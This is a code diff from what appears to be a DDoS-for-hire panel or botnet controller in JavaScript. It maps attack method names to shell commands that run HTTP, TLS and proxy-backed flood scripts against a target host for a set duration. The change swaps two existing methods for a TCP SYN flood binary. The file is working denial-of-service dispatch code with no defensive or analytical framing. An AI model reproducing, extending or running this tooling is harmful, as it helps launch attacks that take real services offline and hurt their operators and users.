@@ -10,7 +10,7 @@ const API_KEY = 'yeah';
 const methods = {
   FLOOD: 'flood.js',
   PRIVZ: 'priv-z',
-  R2: 'r2.js',
+  TCPSYN: 'coli',
   TLS: 'tls.js',
   TLSV2: 'tlsv2.js',
   TLSV3: 'tlsv3.js',
@@ -35,7 +35,7 @@ function generateCommand(method, host, time) {
     case 'FLOOD':     return `node flood.js ${host} ${time} 50 4 proxy.txt`;
     case 'FLOODX':    return `node floodx.js ${host} ${time} 8 3 proxy.txt`;
     case 'FLOODV2':   return `node m-flood.js ${host} ${time} 32 4 proxy.txt --full`;
-    case 'LEGIT':     return `node legit.js GET ${host} ${time} 2 8 proxy.txt`;
+    case 'TCPSYN':     return `./coli ${host} ${port} 16 ${time}`;
     case 'TLSV2':     return `node tlsv2.js ${host} ${time} 64 4 proxy.txt`;
     case 'SPACE':     return `./flh ${host} ${time} 32 4 proxy.txt --origin-kill`;
     case 'SCRAPE':    return `node sc.js`;
